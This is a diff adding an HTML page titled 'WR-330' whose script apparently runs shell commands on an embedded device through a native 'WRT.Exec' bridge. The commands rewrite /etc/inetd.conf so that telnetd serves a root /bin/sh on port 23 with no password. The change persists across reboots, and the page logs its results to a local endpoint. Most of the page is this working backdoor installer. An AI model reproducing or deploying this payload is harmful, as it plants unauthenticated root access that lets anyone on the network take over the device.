@@ -1,0 +1,87 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>WR-330</title>
+<style>
+  html, body { margin: 0; padding: 0; background: #000; }
+  #out {
+    color: #0f0; font-family: monospace; font-size: 20px;
+    padding: 28px; white-space: pre-wrap; word-break: break-all;
+  }
+</style>
+</head>
+<body>
+<div id="out">WR-330: installing persistent root telnet...</div>
+<script>
+(function () {
+  var OUT = document.getElementById('out');
+
+  function post(tag, text) {
+    try {
+      var x = new XMLHttpRequest();
+      x.open('POST', '/log?tag=' + encodeURIComponent(tag), true);
+      x.setRequestHeader('Content-Type', 'text/plain');
+      x.send(String(text).slice(0, 60000));
+    } catch (e) { /* no logging */ }
+  }
+
+  function hasWRT() {
+    return (typeof WRT !== 'undefined') && WRT &&
+           (typeof WRT.Exec === 'function');
+  }
+
+  /*
+   * Idempotent install:
+   *   - drop any previous telnet line
+   *   - add a root shell via the stock busybox telnetd
+   *   - restart the stock inetd (the same script used at boot)
+   *
+   * /etc/inetd.conf is on the writable UBIFS rootfs, so this survives
+   * a reboot.  The line launches /bin/sh directly, so there is no login
+   * or password prompt on port 23.
+   */
+  var CMD =
+    "grep -v '^telnet[[:space:]]' /etc/inetd.conf > /etc/inetd.conf.new; " +
+    "echo 'telnet stream tcp nowait root /usr/sbin/telnetd telnetd -l /bin/sh' " +
+      ">> /etc/inetd.conf.new; " +
+    "mv /etc/inetd.conf.new /etc/inetd.conf; " +
+    "chmod 0644 /etc/inetd.conf; " +
+    "/etc/init.d/S41inetd restart; " +
+    "sleep 1; " +
+    "netstat -lnt | grep ':23' || echo NO_TELNET";
+
+  function install() {
+    post('boot', 'ua=' + navigator.userAgent);
+
+    if (!hasWRT()) {
+      OUT.textContent = 'WR-330: WRT bridge not present; nothing to do.';
+      post('no_wrt', 'WRT missing');
+      return;
+    }
+
+    try {
+      var r = WRT.Exec(CMD) || {};
+      var text = 'status=' + r.status + '\n' +
+                 (r.stdout || '') + (r.stderr || '');
+      OUT.textContent = 'WR-330: persistent root telnet on port 23\n\n' + text;
+      post('result', 'CMD: ' + CMD + '\n' + text);
+    } catch (e) {
+      OUT.textContent = 'WR-330: error: ' + e;
+      post('error', String(e));
+    }
+  }
+
+  /* WRT is normally present immediately, but give the loader a moment. */
+  var tries = 0;
+  (function wait() {
+    if (hasWRT() || tries++ > 40) {
+      install();
+    } else {
+      setTimeout(wait, 250);
+    }
+  })();
+})();
+</script>
+</body>
+</html>
